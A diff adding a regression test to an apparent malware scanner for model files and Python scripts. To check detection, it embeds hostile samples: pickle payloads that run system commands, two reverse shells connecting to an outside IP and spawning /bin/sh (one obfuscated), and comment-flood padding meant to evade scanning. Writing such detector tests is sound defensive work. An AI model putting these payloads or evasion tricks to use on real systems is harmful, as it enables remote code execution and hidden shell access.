@@ -373,5 +373,54 @@ class TestHearthProbeDeepEngine(unittest.TestCase):
         self.assertNotIn("<script>", txt)
 
 
+    def test_rc01_rc06_rc08_blue_hardening_regressions(self) -> None:
+        import io
+        import zipfile
+
+        # RC-01: clean safetensors ending in zero bytes must not be truncated
+        st_meta = json.dumps({"w1": {"dtype": "F32", "shape": [4], "data_offsets": [0, 16]}}).encode("utf-8")
+        clean_st = struct.pack("<Q", len(st_meta)) + st_meta + b"\x00" * 16
+        st_res = hpd.deep_probe_bytes(clean_st, name="clean.safetensors")
+        self.assertFalse(st_res["detected"])
+        self.assertEqual(st_res["tier"], "T0")
+
+        # RC-01 + RC-08: PyTorch ZIP renamed .ckpt with zero-length EOCD comment
+        evil_pkl = b"\x80\x04cposix\nsystem\n\x8c\x07echo hi\x85R."
+        zbuf = io.BytesIO()
+        with zipfile.ZipFile(zbuf, "w", compression=zipfile.ZIP_STORED) as zf:
+            zf.writestr("archive/data.pkl", evil_pkl)
+        ckpt_res = hpd.deep_probe_bytes(zbuf.getvalue(), name="model.ckpt")
+        self.assertTrue(ckpt_res["detected"])
+
+        # RC-08: protocol-0 pickle renamed .bin
+        p0_res = hpd.deep_probe_bytes(b"cposix\nsystem\n(S'id'\ntR.", name="blob.bin")
+        self.assertTrue(p0_res["detected"])
+
+        # RC-06: >131 KiB comment/prose prepended reverse shell remains detected & monotone
+        base_py = (
+            b"import socket, os, subprocess\n"
+            b"s = socket.socket()\n"
+            b"s.connect(('198.51.100.70', 4444))\n"
+            b"os.dup2(s.fileno(), 0); os.dup2(s.fileno(), 1)\n"
+            b"subprocess.call(['/bin/sh', '-i'])\n"
+        )
+        base_r = hpd.deep_probe_bytes(base_py, name="rev.py")
+        c_res = hpd.deep_probe_bytes((b"# benign filler comment\n" * 6500) + base_py, name="flood.py")
+        p_res = hpd.deep_probe_bytes((b"Normal documentation sentence for reader.\n" * 4000) + base_py, name="prose.py")
+        for mr in (c_res, p_res):
+            self.assertTrue(mr["detected"])
+            self.assertGreaterEqual(mr["risk_score_100"] + 1e-6, base_r["risk_score_100"])
+
+        # Concat-obfuscated indirect builtins reverse shell caught cleanly
+        ind_py = (
+            b"b = vars(__builtins__) if isinstance(__builtins__, dict) else globals()\n"
+            b"imp = b['__import__']\n"
+            b"s = imp('socket').socket(); s.connect(('198.51.100.44', 4444))\n"
+            b"getattr(imp('os'), 'du' + 'p2')(s.fileno(), 0)\n"
+            b"imp('subprocess').call(['/bin/' + 'sh'])\n"
+        )
+        self.assertTrue(hpd.deep_probe_bytes(ind_py, name="ind.py")["detected"])
+
+
 if __name__ == "__main__":
     unittest.main()
